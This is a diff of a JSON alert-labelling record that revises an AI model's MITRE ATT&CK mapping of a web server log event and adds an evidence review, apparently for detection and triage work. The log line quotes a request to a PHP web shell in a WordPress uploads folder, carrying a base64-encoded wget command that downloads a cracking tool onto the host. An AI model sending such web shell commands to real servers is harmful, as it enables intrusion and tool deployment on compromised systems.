@@ -1,21 +1,55 @@
 {
   "event_id": "0107c31af47bbead6e8b6908aa94d6539ff4c6e328390badbac147c93dc05efd",
   "alert_id": "0107c31af47bbead6e8b6908aa94d6539ff4c6e328390badbac147c93dc05efd",
-  "status": "suggested",
+  "status": "supported",
   "techniques": [
     {
+      "id": "T1505.003",
+      "name": "Web Shell",
+      "reason": "The request invokes the uploaded PHP endpoint with an encoded command. This is use of the existing web shell.",
       "evidence": [
         {
           "field": "event_message",
-          "quote": "172.19.131.174 - - [24/Jan/2022:03:59:22 +0000] \"GET /wp-content/uploads/2022/01/ekmkimzkps-1642996700.9285.php?wp_meta=WyJ3Z2V0IiwgImh0dHBzOi8vZ2l0aHViLmNvbS9haXQtYWVjaWQvd3BoYXNoY3JhY2svYXJjaGl2ZS9yZWZzL3RhZ3MvdjAuMS50YXIuZ3oiXQ%3D%3D HTTP/1.1\" 200 506741 \"-\" \"python-requests/2.27.1\""
+          "quote": "/wp-content/uploads/2022/01/ekmkimzkps-1642996700.9285.php"
+        },
+        {
+          "field": "event_message",
+          "quote": "wp_meta=WyJ3Z2V0IiwgIm"
         }
-      ],
+      ]
+    },
+    {
       "id": "T1071.001",
-      "reason": "The event message shows an HTTP GET request to a PHP file with a suspicious parameter, using a non-browser user agent, which is consistent with the use of web protocols for communication.",
-      "name": "Web Protocols"
+      "name": "Web Protocols",
+      "reason": "The HTTP query parameter carries a command to the remote shell. Decoding the parameter identifies the requested operation.",
+      "evidence": [
+        {
+          "field": "event_message",
+          "quote": "wp_meta=WyJ3Z2V0IiwgIm"
+        },
+        {
+          "field": "event_message",
+          "quote": "HTTP/1.1"
+        }
+      ]
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "reason": "The decoded request directs the compromised host to download an external tool archive. The server access log establishes the request, not completion of the transfer.",
+      "evidence": [
+        {
+          "field": "event_message",
+          "quote": "wp_meta=WyJ3Z2V0IiwgIm"
+        },
+        {
+          "field": "event_message",
+          "quote": "NoY3JhY2svYXJjaGl"
+        }
+      ]
     }
   ],
-  "note": "The alert shows an HTTP GET request to a PHP file with a suspicious high-entropy parameter, using the 'python-requests' user agent. This is evidence of web protocol usage, but there is no direct evidence of command-and-control or adversarial communication. The evidence supports the use of web protocols, but not necessarily malicious use beyond the suspicious request.",
+  "note": "URL and Base64 decoding of the captured parameter identifies the requested command. HTTP status records the web response and does not establish command success.",
   "calls": [
     {
       "attempt": 1,
@@ -118,7 +152,7 @@
       "latency_seconds": 2.552
     }
   ],
-  "review_status": "pending_human_review",
+  "review_status": "evidence_reviewed",
   "is_ground_truth": false,
   "input_sha256": "a21c115ca830a66eaf3ff4572f3a6464e94e0f3292f169fa9aed5e7de2342f26",
   "started_at": "2026-11-08T03:29:50.965092+00:00",
@@ -179,5 +213,34 @@
     "T1071",
     "T1071.001"
   ],
-  "latency_seconds": 9.234
+  "latency_seconds": 9.234,
+  "model_assessment": {
+    "status": "suggested",
+    "techniques": [
+      {
+        "evidence": [
+          {
+            "field": "event_message",
+            "quote": "172.19.131.174 - - [24/Jan/2022:03:59:22 +0000] \"GET /wp-content/uploads/2022/01/ekmkimzkps-1642996700.9285.php?wp_meta=WyJ3Z2V0IiwgImh0dHBzOi8vZ2l0aHViLmNvbS9haXQtYWVjaWQvd3BoYXNoY3JhY2svYXJjaGl2ZS9yZWZzL3RhZ3MvdjAuMS50YXIuZ3oiXQ%3D%3D HTTP/1.1\" 200 506741 \"-\" \"python-requests/2.27.1\""
+          }
+        ],
+        "id": "T1071.001",
+        "reason": "The event message shows an HTTP GET request to a PHP file with a suspicious parameter, using a non-browser user agent, which is consistent with the use of web protocols for communication.",
+        "name": "Web Protocols"
+      }
+    ],
+    "note": "The alert shows an HTTP GET request to a PHP file with a suspicious high-entropy parameter, using the 'python-requests' user agent. This is evidence of web protocol usage, but there is no direct evidence of command-and-control or adversarial communication. The evidence supports the use of web protocols, but not necessarily malicious use beyond the suspicious request."
+  },
+  "evidence_review": {
+    "reviewer": "OpenAI Codex",
+    "reviewed_on": "2026-12-03",
+    "observations": [
+      "/wp-content/uploads/2022/01/ekmkimzkps-1642996700.9285.php",
+      "wp_meta=WyJ3Z2V0IiwgIm",
+      "NoY3JhY2svYXJjaGl"
+    ],
+    "ait_event_labels": [
+      "webshell_cmd"
+    ]
+  }
 }
